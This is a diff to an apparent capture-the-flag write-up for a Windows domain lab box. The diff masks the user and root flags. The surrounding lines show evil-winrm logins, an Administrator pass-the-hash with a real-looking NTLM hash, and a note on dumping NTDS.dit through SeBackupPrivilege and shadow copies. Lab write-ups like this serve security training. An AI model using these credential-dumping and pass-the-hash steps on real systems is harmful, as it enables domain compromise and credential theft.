@@ -80,7 +80,7 @@ impacket-changepasswd 'baby.vl/Caroline.Robinson:BabyStart123!@10.129.234.71' \
 
 evil-winrm -i 10.129.234.71 -u Caroline.Robinson -p 'BamboBambo123!'
 *Evil-WinRM* PS C:\Users\Caroline.Robinson\Desktop> cat user.txt
-# 62f9741980635a3055e71958db9dea87
+# 62f97***************************
 ```
 
 ## Privilege escalation — SeBackupPrivilege → NTDS.dit
@@ -112,7 +112,7 @@ Pass-the-hash as Administrator and read root:
 ```bash
 evil-winrm -i baby.vl -u Administrator -H 'ee4457ae59f1e3fbd764e33d9cef123d'
 *Evil-WinRM* PS C:\Users\Administrator\Desktop> cat root.txt
-# 512a9684b6da6ff82b89eb06420dcea3
+# 512a9***************************
 ```
 
 > Note: `SeBackupPrivilege` reads the file but doesn't bypass the live-file lock on `NTDS.dit` — that's what the Volume Shadow Copy is for. The DLL-based method (`SeBackupPrivilegeCmdLets.dll`) and the `reg save` of the SYSTEM hive together give you a consistent, offline-dumpable pair.
